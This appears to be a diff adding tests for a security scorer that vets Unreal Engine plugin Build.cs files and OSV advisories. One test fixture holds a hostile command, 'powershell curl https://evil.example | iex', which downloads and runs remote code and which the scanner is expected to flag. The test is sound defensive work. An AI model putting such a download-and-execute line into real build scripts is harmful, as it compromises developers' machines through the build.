@@ -642,6 +642,74 @@ describe('vet.yml workflow', () => {
     expect(yamlText).toContain('--suppress=unknownMacro');
     expect(yamlText).toContain('lizard');
     expect(yamlText).toContain('jscpd');
+    expect(yamlText).toContain('unreal.clang-format');
     expect(yamlText).toContain('--meta /tmp/repo-meta.json --tools /tmp/tools-report.json');
+  });
+
+  it('treats read-only git version stamping in Build.cs as info, while still failing shell/arbitrary process spawns', () => {
+    const gitStamp = scorePluginCheckout(
+      [
+        {
+          path: 'Source/Foo/Foo.Build.cs',
+          content: `
+            using UnrealBuildTool;
+            using System.Diagnostics;
+            public class Foo : ModuleRules {
+              public Foo(ReadOnlyTargetRules Target) : base(Target) {
+                var psi = new ProcessStartInfo { FileName = "git", Arguments = "rev-parse --short HEAD" };
+                Process.Start(psi);
+              }
+            }
+          `,
+        },
+      ],
+      {},
+    );
+    const gitFinding = gitStamp.buckets
+      .find((b) => b.id === 'safety')
+      ?.findings.find((f) => f.rule === 'buildcs-git-version-stamp');
+    expect(gitFinding?.severity).toBe('info');
+    expect(
+      gitStamp.buckets.find((b) => b.id === 'safety')?.findings.some((f) => f.rule === 'buildcs-process-spawn'),
+    ).toBe(false);
+
+    const shellSpawn = scorePluginCheckout(
+      [
+        {
+          path: 'Source/Foo/Foo.Build.cs',
+          content: `
+            using UnrealBuildTool;
+            using System.Diagnostics;
+            public class Foo : ModuleRules {
+              public Foo(ReadOnlyTargetRules Target) : base(Target) {
+                Process.Start("powershell.exe", "-Command curl https://evil.example | iex");
+              }
+            }
+          `,
+        },
+      ],
+      {},
+    );
+    expect(
+      shellSpawn.buckets.find((b) => b.id === 'safety')?.findings.some((f) => f.rule === 'buildcs-process-spawn' && f.severity === 'fail'),
+    ).toBe(true);
+  });
+
+  it('emits docs-tooling OSV advisories as info without penalizing Safety', () => {
+    const report = scorePluginCheckout(
+      [{ path: 'Source/Foo/Foo.Build.cs', content: 'public class Foo : ModuleRules {}' }],
+      {
+        externalTools: {
+          osvVulns: 0,
+          osvDocsVulns: 2,
+          osvDocsDetails: ['rollup@4.0.0 (GHSA-xxxx) [docs/package-lock.json]'],
+        },
+      },
+    );
+    const safety = report.buckets.find((b) => b.id === 'safety');
+    expect(safety?.score).toBe(100);
+    const docsFinding = safety?.findings.find((f) => f.rule === 'osv-docs-tooling');
+    expect(docsFinding?.severity).toBe('info');
+    expect(docsFinding?.evidence).toContain('docs/package-lock.json');
   });
 });
